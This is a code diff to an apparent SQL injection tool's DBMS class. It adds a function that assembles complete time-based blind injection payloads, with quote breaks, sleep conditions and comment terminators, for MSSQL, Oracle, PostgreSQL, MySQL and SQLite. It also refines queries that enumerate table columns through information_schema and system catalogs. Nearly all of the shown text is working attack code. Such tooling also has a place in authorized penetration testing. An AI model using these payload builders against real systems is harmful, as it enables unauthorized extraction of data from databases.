@@ -25,16 +25,29 @@ class DBMS:
         return " || ".join(parts)
 
     def sleep_expr(self, seconds: int) -> str:
-        """Return SQL expression that sleeps `seconds` on truthy condition."""
+        """Return a boolean-safe SQL expression that sleeps `seconds` when `{cond}` is true.
+
+        Note: MSSQL requires stacked queries (`IF ({cond}) WAITFOR DELAY ...`); use
+        `sleep_payload()` for full injection payloads across all DBMS engines.
+        Real SQLite has no native SLEEP() function (only works with a custom UDF).
+        """
         if self.name == "mssql":
-            return f"(SELECT CASE WHEN ({{cond}}) THEN 1 ELSE 0 END) * 1;WAITFOR DELAY '0:0:{seconds}'--"
+            return f"IF ({{cond}}) WAITFOR DELAY '0:0:{seconds}'"
         if self.name == "oracle":
-            return f"(SELECT CASE WHEN ({{cond}}) THEN 1 ELSE 0 END FROM dual WHERE ({{cond}}) AND DBMS_PIPE.RECEIVE_MESSAGE('a', {seconds}) IS NULL)"
+            return f"(CASE WHEN ({{cond}}) THEN DBMS_PIPE.RECEIVE_MESSAGE('a',{seconds}) ELSE 0 END) IS NOT NULL"
         if self.name == "postgres":
-            return f"CASE WHEN ({{cond}}) THEN pg_sleep({seconds}) ELSE pg_sleep(0) END"
+            return f"(SELECT CASE WHEN ({{cond}}) THEN (SELECT 1 FROM pg_sleep({seconds})) ELSE 1 END)=1"
         if self.name == "mysql":
-            return f"IF(({{cond}}),SLEEP({seconds}),0)"
-        return f"CASE WHEN ({{cond}}) THEN 1 ELSE 0 END"  # sqlite has no sleep
+            return f"IF(({{cond}}),SLEEP({seconds}),0)=0"
+        return f"(CASE WHEN ({{cond}}) THEN SLEEP({seconds}) ELSE 0 END)=0"
+
+    def sleep_payload(self, base_value: str, cond: str, seconds: int,
+                      quote_char: str = "'", comment: str = "--") -> str:
+        """Build a full time-based SQLi payload for the configured DBMS."""
+        if self.name == "mssql":
+            return f"{base_value}{quote_char}; IF ({cond}) WAITFOR DELAY '0:0:{seconds}'{comment}"
+        expr = self.sleep_expr(seconds).format(cond=cond)
+        return f"{base_value}{quote_char} AND {expr}{comment}"
 
     def version_expr(self) -> str:
         return {
@@ -73,13 +86,14 @@ class DBMS:
         }.get(self.name, "(SELECT GROUP_CONCAT(name, ',') FROM sqlite_master WHERE type='table')")
 
     def columns_expr(self, table: str) -> str:
+        safe = table.replace("'", "''")
         return {
-            "sqlite": f"(SELECT GROUP_CONCAT(name, ',') FROM pragma_table_info('{table}'))",
-            "mysql": f"(SELECT GROUP_CONCAT(column_name) FROM information_schema.columns WHERE table_name='{table}')",
-            "mssql": f"(SELECT STRING_AGG(name, ',') FROM sys.columns WHERE object_id=OBJECT_ID('{table}'))",
-            "postgres": f"(SELECT string_agg(column_name, ',') FROM information_schema.columns WHERE table_name='{table}')",
-            "oracle": f"(SELECT LISTAGG(column_name, ',') WITHIN GROUP (ORDER BY column_name) FROM user_tab_columns WHERE table_name=UPPER('{table}'))",
-        }.get(self.name, f"(SELECT GROUP_CONCAT(name, ',') FROM pragma_table_info('{table}'))")
+            "sqlite": f"(SELECT GROUP_CONCAT(name, ',') FROM pragma_table_info('{safe}'))",
+            "mysql": f"(SELECT GROUP_CONCAT(column_name) FROM information_schema.columns WHERE table_name='{safe}')",
+            "mssql": f"(SELECT STRING_AGG(name, ',') FROM sys.columns WHERE object_id=OBJECT_ID('{safe}'))",
+            "postgres": f"(SELECT string_agg(column_name, ',') FROM information_schema.columns WHERE table_name='{safe}')",
+            "oracle": f"(SELECT LISTAGG(column_name, ',') WITHIN GROUP (ORDER BY column_name) FROM user_tab_columns WHERE table_name=UPPER('{safe}'))",
+        }.get(self.name, f"(SELECT GROUP_CONCAT(name, ',') FROM pragma_table_info('{safe}'))")
 
     def data_expr(self, table: str, column: str, row: int) -> str:
         # row is 0-based; oracle/mssql use different row-limiting
